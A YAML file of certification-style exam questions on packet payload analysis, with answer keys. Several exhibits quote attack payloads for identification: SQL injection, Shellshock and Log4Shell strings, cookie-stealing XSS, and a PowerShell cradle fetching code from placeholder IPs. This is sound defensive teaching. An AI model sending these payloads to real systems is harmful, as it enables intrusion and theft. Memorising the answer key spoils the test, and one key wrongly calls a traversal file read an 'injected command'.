@@ -1,0 +1,586 @@
+certification: ccnacbr-200-201-v1.2
+topic: 4.7.f
+questions:
+- id: ccnacbr-200-201-v1.2-4.7.f-q0001
+  difficulty: easy
+  type: single
+  question: In packet analysis, what is the payload?
+  choices:
+  - id: A
+    text: The data carried after the protocol headers
+    explanation: Correct. Payload is the content the headers deliver, such as an HTTP request inside a TCP segment.
+  - id: B
+    text: The checksum value and length field at the start of every IP header, used for error detection
+    explanation: Incorrect. These are header fields.
+  - id: C
+    text: The MAC address of the next hop
+    explanation: Incorrect. MAC addresses are in the Ethernet header.
+  - id: D
+    text: The TTL value
+    explanation: Incorrect. TTL is an IP header field.
+  answer:
+  - A
+  explanation: Headers route and deliver; payload carries the application content where exploits and data live.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0002
+  difficulty: easy
+  type: single
+  question: Which Wireshark pane shows the raw bytes of the selected packet in hexadecimal and ASCII?
+  choices:
+  - id: A
+    text: The packet list pane, which shows one line per packet with the full payload in the Info column
+    explanation: Incorrect. The list shows summaries, not full bytes.
+  - id: B
+    text: The packet bytes pane
+    explanation: Correct. It displays the hex dump with an ASCII column.
+  - id: C
+    text: The status bar
+    explanation: Incorrect. The status bar shows counts and profile.
+  - id: D
+    text: The filter toolbar
+    explanation: Incorrect. The toolbar is for display filters.
+  answer:
+  - B
+  explanation: Selecting a field in the details pane highlights its bytes in the bytes pane.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0003
+  difficulty: easy
+  type: single
+  question: Which Wireshark display filter finds packets whose payload contains the string 'powershell'?
+  choices:
+  - id: A
+    text: ip.src == "powershell" || ip.dst == "powershell", which checks the payload of each packet
+    explanation: Incorrect. Address fields cannot contain strings.
+  - id: B
+    text: tcp.port == powershell
+    explanation: Incorrect. Ports are numbers.
+  - id: C
+    text: frame contains "powershell"
+    explanation: Correct. 'contains' searches the bytes of the frame for the string (case-sensitive).
+  - id: D
+    text: eth.type == powershell
+    explanation: Incorrect. EtherType is a number.
+  answer:
+  - C
+  explanation: Use 'matches' for case-insensitive regex, e.g. frame matches "(?i)powershell".
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0004
+  difficulty: easy
+  type: single
+  question: Why is payload analysis limited for HTTPS traffic captured without keys?
+  choices:
+  - id: A
+    text: HTTPS packets do not carry any payload because all data is sent in the TCP options field
+    explanation: Incorrect. HTTPS payload is in TLS records inside TCP.
+  - id: B
+    text: Wireshark refuses to open HTTPS captures
+    explanation: Incorrect. Wireshark opens them but cannot decrypt without keys.
+  - id: C
+    text: HTTPS uses ICMP
+    explanation: Incorrect. HTTPS uses TCP (or QUIC over UDP).
+  - id: D
+    text: The application payload is encrypted
+    explanation: Correct. Without session keys, only TLS records are visible, not HTTP content.
+  answer:
+  - D
+  explanation: Metadata (SNI, certificates, sizes) remains; content needs decryption.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0005
+  difficulty: easy
+  type: single
+  question: What does 'Follow TCP Stream' help an analyst do with payloads?
+  choices:
+  - id: A
+    text: Read the reassembled conversation as the applications exchanged it
+    explanation: Correct. It combines segments into a readable client/server dialogue.
+  - id: B
+    text: Remove the payloads from all packets so that the capture file becomes smaller for archiving
+    explanation: Incorrect. It does not edit the capture.
+  - id: C
+    text: Change the destination of packets
+    explanation: Incorrect. Analysis does not alter traffic.
+  - id: D
+    text: Generate NetFlow records
+    explanation: Incorrect. It does not create flow records.
+  answer:
+  - A
+  explanation: Reassembly matters because one request may span several segments.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0006
+  difficulty: easy
+  type: single
+  question: Which payload string in an HTTP request is a strong sign of a directory traversal attempt?
+  choices:
+  - id: A
+    text: GET /index.html HTTP/1.1 followed by a normal Host header and browser User-Agent
+    explanation: Incorrect. This is a normal request.
+  - id: B
+    text: ../../etc/passwd
+    explanation: Correct. Repeated ../ sequences try to climb out of the web root to read system files.
+  - id: C
+    text: 'Accept-Language: en-US'
+    explanation: Incorrect. This is a normal header.
+  - id: D
+    text: 'Connection: keep-alive'
+    explanation: Incorrect. This is a normal header.
+  answer:
+  - B
+  explanation: Also watch for encoded forms like %2e%2e%2f.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0007
+  difficulty: medium
+  type: single
+  question: Review the exhibit. What kind of attack does the payload contain?
+  exhibit: |
+    POST /login.php HTTP/1.1
+    Host: portal.example.com
+    Content-Type: application/x-www-form-urlencoded
+    Content-Length: 44
+
+    username=admin' OR '1'='1&password=anything
+  choices:
+  - id: A
+    text: Cross-site scripting, because single quotes are used to inject JavaScript into the page
+    explanation: Incorrect. No script tags or JavaScript are present.
+  - id: B
+    text: Command injection
+    explanation: Incorrect. No shell metacharacters such as ; or | followed by commands.
+  - id: C
+    text: SQL injection attempting to bypass login
+    explanation: Correct. ' OR '1'='1 makes the WHERE clause always true, a classic authentication bypass.
+  - id: D
+    text: Directory traversal
+    explanation: Incorrect. No ../ sequences are present.
+  answer:
+  - C
+  explanation: 'Recognise injection classes from payload syntax: SQL (quotes, OR, UNION), XSS (<script>), command (; | `), traversal (../).'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0008
+  difficulty: medium
+  type: multiple
+  question: Which two payload features suggest an encoded or obfuscated PowerShell command in an HTTP response? (Choose two.)
+  choices:
+  - id: A
+    text: A long base64 string passed to '-EncodedCommand' or '-enc'
+    explanation: Correct. PowerShell accepts base64-encoded commands, often used to hide intent.
+  - id: B
+    text: A standard HTML <title> tag
+    explanation: Incorrect. Normal page markup.
+  - id: C
+    text: Use of 'IEX' with 'New-Object Net.WebClient' and 'DownloadString'
+    explanation: Correct. This download-and-execute pattern is a common cradle.
+  - id: D
+    text: A CSS colour definition
+    explanation: Incorrect. Normal styling.
+  - id: E
+    text: A Content-Length header
+    explanation: Incorrect. Normal HTTP header.
+  answer:
+  - A
+  - C
+  explanation: Decode base64 (UTF-16LE for -enc) to read the real command.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0009
+  difficulty: medium
+  type: single
+  question: 'An analyst sees the payload ''GET /cgi-bin/status HTTP/1.1'' with header ''User-Agent: () { :; }; /bin/bash -c "wget http://203.0.113.9/x"''. What vulnerability does this payload target?'
+  choices:
+  - id: A
+    text: Heartbleed, which reads OpenSSL memory by sending a malformed request in the HTTP User-Agent header
+    explanation: Incorrect. Heartbleed targets the TLS heartbeat extension, not HTTP headers.
+  - id: B
+    text: SQL injection
+    explanation: Incorrect. No SQL syntax is present.
+  - id: C
+    text: Log4Shell
+    explanation: Incorrect. Log4Shell uses ${jndi:...} strings.
+  - id: D
+    text: Shellshock (Bash function definition handling)
+    explanation: Correct. The '() { :; };' prefix is the Shellshock trigger in environment variables set by CGI.
+  answer:
+  - D
+  explanation: Payload fingerprints identify exploit families quickly.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0010
+  difficulty: medium
+  type: single
+  question: Review the exhibit. What does the payload show?
+  exhibit: |
+    GET / HTTP/1.1
+    Host: app.example.com
+    User-Agent: ${jndi:ldap://198.51.100.7:1389/a}
+    X-Api-Version: ${jndi:ldap://198.51.100.7:1389/a}
+  choices:
+  - id: A
+    text: A Log4Shell-style JNDI lookup injection in a header
+    explanation: Correct. ${jndi:ldap://...} in a logged header triggers remote class loading in vulnerable Log4j versions.
+  - id: B
+    text: A normal browser User-Agent string sent by a common desktop web browser to the web server
+    explanation: Incorrect. Browsers do not send ${jndi:...} strings.
+  - id: C
+    text: An SMTP command
+    explanation: Incorrect. The payload is an HTTP request.
+  - id: D
+    text: A DNS query
+    explanation: Incorrect. This is HTTP, though the exploit may trigger DNS/LDAP lookups later.
+  answer:
+  - A
+  explanation: After such payloads, check for outbound LDAP/RMI/DNS from the server to the attacker's host.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0011
+  difficulty: medium
+  type: single
+  question: How can an analyst confirm the file type of a payload transferred in a stream, regardless of the declared Content-Type?
+  choices:
+  - id: A
+    text: Trust the file extension in the URL, since web servers always serve files with correct extensions
+    explanation: Incorrect. Extensions are easily faked.
+  - id: B
+    text: Check the first bytes (magic number) of the file data
+    explanation: Correct. Magic bytes such as 'MZ', '%PDF' or 'PK' reveal the real format.
+  - id: C
+    text: Look at the TCP window size
+    explanation: Incorrect. Window size is unrelated to file type.
+  - id: D
+    text: Check the IP TTL
+    explanation: Incorrect. TTL is unrelated to file type.
+  answer:
+  - B
+  explanation: Mismatches between declared type and magic bytes are suspicious.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0012
+  difficulty: medium
+  type: single
+  question: A payload in a captured HTTP response contains '<script>document.location="http://203.0.113.5/c?"+document.cookie</script>' inside a comment field of a forum page. What attack is this?
+  choices:
+  - id: A
+    text: SQL injection that dumps the database tables directly to the attacker's server
+    explanation: Incorrect. There is no SQL syntax.
+  - id: B
+    text: Directory traversal
+    explanation: Incorrect. No path manipulation.
+  - id: C
+    text: Stored cross-site scripting that steals session cookies
+    explanation: Correct. Script stored in page content runs in visitors' browsers and sends their cookies to the attacker.
+  - id: D
+    text: ARP poisoning
+    explanation: Incorrect. ARP is a Layer 2 protocol.
+  answer:
+  - C
+  explanation: XSS payloads run in the victim's browser; HttpOnly cookies and output encoding mitigate them.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0013
+  difficulty: medium
+  type: single
+  question: Which Suricata rule keyword matches a specific byte sequence or string in the payload?
+  choices:
+  - id: A
+    text: flow, which describes the payload bytes that the rule must find in the reassembled stream
+    explanation: Incorrect. flow sets direction and state, not content.
+  - id: B
+    text: sid
+    explanation: Incorrect. sid is the rule identifier.
+  - id: C
+    text: classtype
+    explanation: Incorrect. classtype labels the rule category.
+  - id: D
+    text: content
+    explanation: Correct. content matches literal strings or hex bytes such as |4d 5a|.
+  answer:
+  - D
+  explanation: Modifiers such as nocase, offset, depth, distance and within refine content matches.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0014
+  difficulty: medium
+  type: single
+  question: A capture shows an SMB2 write of a file whose payload begins with '4D 5A' and contains the string 'This program cannot be run in DOS mode'. What is being written?
+  choices:
+  - id: A
+    text: A Windows PE executable
+    explanation: Correct. 'MZ' header and the DOS stub string identify a PE file.
+  - id: B
+    text: A plain-text log file that contains a message about DOS compatibility from an old application
+    explanation: Incorrect. The MZ header shows a binary executable.
+  - id: C
+    text: A JPEG image
+    explanation: Incorrect. JPEGs start with FF D8 FF.
+  - id: D
+    text: A ZIP archive
+    explanation: Incorrect. ZIPs start with 50 4B.
+  answer:
+  - A
+  explanation: Executables copied over SMB to admin shares are a lateral movement sign.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0015
+  difficulty: medium
+  type: single
+  question: Which characteristic of a payload suggests it is encrypted or compressed rather than plain text?
+  choices:
+  - id: A
+    text: Readable English words separated by spaces and normal punctuation throughout the stream
+    explanation: Incorrect. That indicates plain text.
+  - id: B
+    text: High entropy, with bytes spread almost uniformly
+    explanation: Correct. Encryption and compression produce near-random byte distributions.
+  - id: C
+    text: Repeated identical bytes
+    explanation: Incorrect. That indicates low entropy.
+  - id: D
+    text: 'An HTTP header with Content-Type: text/html'
+    explanation: Incorrect. This declares HTML text.
+  answer:
+  - B
+  explanation: Entropy analysis helps spot hidden data in protocols that should carry text (DNS, HTTP parameters).
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0016
+  difficulty: medium
+  type: single
+  question: 'A Telnet stream payload shows ''login: admin'' followed by ''Password: Lab#2026x''. What is the main lesson for the organisation?'
+  choices:
+  - id: A
+    text: The password is too long and should be shortened so that it is not visible in captures
+    explanation: Incorrect. Length does not affect visibility; encryption does.
+  - id: B
+    text: Telnet encrypts passwords but not usernames
+    explanation: Incorrect. Telnet encrypts nothing.
+  - id: C
+    text: Clear-text protocols expose credentials to anyone who can capture traffic
+    explanation: Correct. Telnet sends keystrokes, including passwords, without encryption.
+  - id: D
+    text: Wireshark adds passwords to captures
+    explanation: Incorrect. Wireshark only displays captured data.
+  answer:
+  - C
+  explanation: Replace Telnet, FTP and HTTP-basic over clear text with SSH, SFTP and HTTPS.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0017
+  difficulty: hard
+  type: single
+  question: Review the exhibit. What does the decoded payload do?
+  exhibit: |
+    Captured payload (HTTP response body, excerpt):
+    powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA...
+
+    Decoded (UTF-16LE):
+    IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.44/s.ps1')
+  choices:
+  - id: A
+    text: Lists the contents of the user's desktop and prints them to the console window without network access
+    explanation: Incorrect. The decoded command contacts a remote URL.
+  - id: B
+    text: Changes the user's password
+    explanation: Incorrect. No password-change command is present.
+  - id: C
+    text: Encrypts the disk
+    explanation: Incorrect. No encryption commands are present.
+  - id: D
+    text: Downloads and runs a script from 203.0.113.44 in memory
+    explanation: Correct. The base64 decodes to an IEX DownloadString cradle that executes remote code.
+  answer:
+  - D
+  explanation: PowerShell -enc uses base64 of UTF-16LE text; decoding reveals the true action.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0018
+  difficulty: hard
+  type: single
+  question: An IDS rule looks for 'cmd.exe' in payloads. Attackers send 'c%6dd.exe' in a URL. Which processing is needed for the rule to still match?
+  choices:
+  - id: A
+    text: URL normalisation (percent-decoding) before matching in the HTTP URI buffer
+    explanation: Correct. Decoding %6d to 'm' restores the string the rule expects.
+  - id: B
+    text: Disabling stream reassembly so that each character is checked separately in its own packet
+    explanation: Incorrect. Reassembly helps matching; disabling it hurts.
+  - id: C
+    text: Converting the payload to EBCDIC
+    explanation: Incorrect. EBCDIC is unrelated.
+  - id: D
+    text: Matching only on the TCP header
+    explanation: Incorrect. The string is in the payload.
+  answer:
+  - A
+  explanation: Use normalised HTTP buffers (http.uri) in rules rather than raw packet matching.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0019
+  difficulty: hard
+  type: multiple
+  question: Which two payload elements in a captured email are the strongest indicators of a phishing attempt aimed at credential theft? (Choose two.)
+  choices:
+  - id: A
+    text: A standard company email signature
+    explanation: Incorrect. Signatures are normal.
+  - id: B
+    text: A link whose visible text names the company portal but whose href points to a look-alike domain
+    explanation: Correct. Mismatched link text and target is a classic deception.
+  - id: C
+    text: A Date header
+    explanation: Incorrect. All emails have one.
+  - id: D
+    text: An HTML form or link requesting the user to 'verify' their password urgently
+    explanation: Correct. Urgency plus credential requests are typical social engineering.
+  - id: E
+    text: A plain-text MIME part
+    explanation: Incorrect. Many legitimate emails include one.
+  answer:
+  - B
+  - D
+  explanation: Analyse payload content (links, forms, attachments) together with headers.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0020
+  difficulty: hard
+  type: single
+  question: Review the exhibit. The server's response payload reveals what about the attack outcome?
+  exhibit: |
+    Request:  GET /tools/view.php?file=../../../../etc/passwd HTTP/1.1
+    Response: HTTP/1.1 200 OK
+              Content-Type: text/plain
+              root:x:0:0:root:/root:/bin/bash
+              daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+              www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+  choices:
+  - id: A
+    text: The attack failed, since the response is plain text and real attacks always produce HTML error pages
+    explanation: Incorrect. The body shows successful output.
+  - id: B
+    text: The injected command ran, and the attacker obtained the contents of /etc/passwd
+    explanation: Correct. The response body contains passwd-format lines, proving file read.
+  - id: C
+    text: The server returned a 404 error
+    explanation: Incorrect. The status is 200.
+  - id: D
+    text: The response is encrypted and cannot be read
+    explanation: Incorrect. The payload is clear text.
+  answer:
+  - B
+  explanation: Response payloads are the best evidence of impact for web attacks.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0021
+  difficulty: hard
+  type: single
+  question: An analyst must determine whether an HTTP payload contained a known malicious file without opening it. Which approach is best?
+  choices:
+  - id: A
+    text: Open the file in the default application on the analyst's workstation to see what it does when run normally
+    explanation: Incorrect. Opening it risks infection.
+  - id: B
+    text: Delete the capture so the file cannot spread
+    explanation: Incorrect. Deleting evidence prevents analysis.
+  - id: C
+    text: Export the object, hash it, and compare against threat intelligence in an isolated environment
+    explanation: Correct. Hashing identifies known samples safely.
+  - id: D
+    text: Forward the file to all employees as a warning
+    explanation: Incorrect. Distributing malware is dangerous.
+  answer:
+  - C
+  explanation: 'Safe handling: isolate, hash, look up, then sandbox if needed.'
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
+- id: ccnacbr-200-201-v1.2-4.7.f-q0022
+  difficulty: hard
+  type: single
+  question: 'A capture shows an HTTP POST with ''Content-Type: image/png'', but the body starts with ''PK\x03\x04'' and contains file names like ''docs/finance.xlsx''. What does this indicate?'
+  choices:
+  - id: A
+    text: A normal PNG image upload to a photo sharing site that the user visits during the lunch break
+    explanation: Incorrect. PNG files start with 89 50 4E 47.
+  - id: B
+    text: A corrupted DNS response
+    explanation: Incorrect. This is HTTP, not DNS.
+  - id: C
+    text: An SMTP attachment
+    explanation: Incorrect. The traffic is HTTP POST.
+  - id: D
+    text: A ZIP archive disguised as an image, likely data exfiltration
+    explanation: Correct. PK 03 04 is a ZIP header, and the file names suggest staged documents.
+  answer:
+  - D
+  explanation: Payload-vs-label mismatches are strong evidence of deliberate disguise.
+  references:
+  - https://learningcontent.cisco.com/documents/marketing/exam-topics/200-201-CCNACBR-v1.2_02July2025.pdf
+  - https://www.wireshark.org/docs/wsug_html_chunked/ChAdvFollowStreamSection.html
+  - https://docs.suricata.io/en/latest/rules/payload-keywords.html
+  source: original
